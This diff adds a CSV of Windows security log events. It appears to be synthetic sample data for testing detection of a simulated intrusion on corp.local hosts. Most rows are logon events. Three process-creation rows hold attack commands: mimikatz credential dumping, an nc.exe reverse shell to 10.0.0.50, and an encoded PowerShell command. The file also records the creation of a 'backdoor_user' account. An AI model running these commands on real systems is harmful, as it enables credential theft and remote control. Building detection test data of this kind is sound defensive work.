@@ -1,0 +1,18 @@
+CommandLine,Computer,EventID,IpAddress,LogonType,Message,NewProcessName,ParentProcessName,Privileges,Status,SubjectUserName,TargetUserName,TimeCreated
+,DC01.corp.local,4625,10.0.0.50,3,An account failed to log on,,,,0xC000006D,SYSTEM,administrator,2026-09-10T20:19:31.694054
+,DC01.corp.local,4625,10.0.0.50,3,An account failed to log on,,,,0xC000006D,SYSTEM,administrator,2026-09-10T20:20:31.694054
+,DC01.corp.local,4625,10.0.0.50,3,An account failed to log on,,,,0xC000006D,SYSTEM,administrator,2026-09-10T20:21:31.694054
+,DC01.corp.local,4625,10.0.0.50,3,An account failed to log on,,,,0xC000006D,SYSTEM,administrator,2026-09-10T20:22:31.694054
+,DC01.corp.local,4625,10.0.0.50,3,An account failed to log on,,,,0xC000006D,SYSTEM,administrator,2026-09-10T20:23:31.694054
+,DC01.corp.local,4625,10.0.0.50,3,An account failed to log on,,,,0xC000006D,SYSTEM,administrator,2026-09-10T20:24:31.694054
+,DC01.corp.local,4625,10.0.0.50,3,An account failed to log on,,,,0xC000006D,SYSTEM,administrator,2026-09-10T20:25:31.694054
+,DC01.corp.local,4625,10.0.0.50,3,An account failed to log on,,,,0xC000006D,SYSTEM,administrator,2026-09-10T20:26:31.694054
+,WS01.corp.local,4624,192.168.1.100,2,An account was successfully logged on,,,,,john.doe,john.doe,2026-09-10T20:29:31.694054
+,WS01.corp.local,4624,192.168.1.100,2,An account was successfully logged on,,,,,john.doe,john.doe,2026-09-10T20:34:31.694054
+,WS01.corp.local,4624,192.168.1.100,2,An account was successfully logged on,,,,,john.doe,john.doe,2026-09-10T20:39:31.694054
+C:\Tools\mimikatz.exe privilege::debug sekurlsa::logonpasswords,WS01.corp.local,4688,,,A new process has been created: mimikatz.exe,C:\Windows\System32\mimikatz.exe,C:\Windows\System32\cmd.exe,,,admin,,2026-09-10T20:39:31.694054
+nc.exe -e cmd.exe 10.0.0.50 4444,WS01.corp.local,4688,,,A new process has been created: nc.exe,C:\Windows\System32\nc.exe,C:\Windows\System32\cmd.exe,,,admin,,2026-09-10T20:42:31.694054
+powershell.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQ==,WS01.corp.local,4688,,,A new process has been created: powershell.exe,C:\Windows\System32\powershell.exe,C:\Windows\System32\cmd.exe,,,admin,,2026-09-10T20:45:31.694054
+,DC01.corp.local,4672,,,Special privileges assigned to new logon,,,SeDebugPrivilege SeBackupPrivilege SeRestorePrivilege SeTakeOwnershipPrivilege,,admin,,2026-09-10T20:54:31.694054
+,DC01.corp.local,4720,,,A user account was created,,,,,admin,backdoor_user,2026-09-10T20:59:31.694054
+,DC01.corp.local,4726,,,A user account was deleted,,,,,admin,temp_user,2026-09-10T21:04:31.694054
